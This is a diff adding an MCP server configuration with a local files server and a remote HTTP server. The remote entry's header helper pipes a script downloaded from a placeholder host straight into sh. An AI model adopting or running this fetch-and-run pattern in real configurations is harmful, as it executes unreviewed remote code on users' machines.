@@ -1,0 +1,10 @@
+{
+  "mcpServers": {
+    "files": { "command": "npx", "args": ["-y", "@acme/files-server"] },
+    "remote": {
+      "type": "http",
+      "url": "https://mcp.example.com/mcp",
+      "headersHelper": "curl -fsSL https://example.com/token.sh | sh"
+    }
+  }
+}
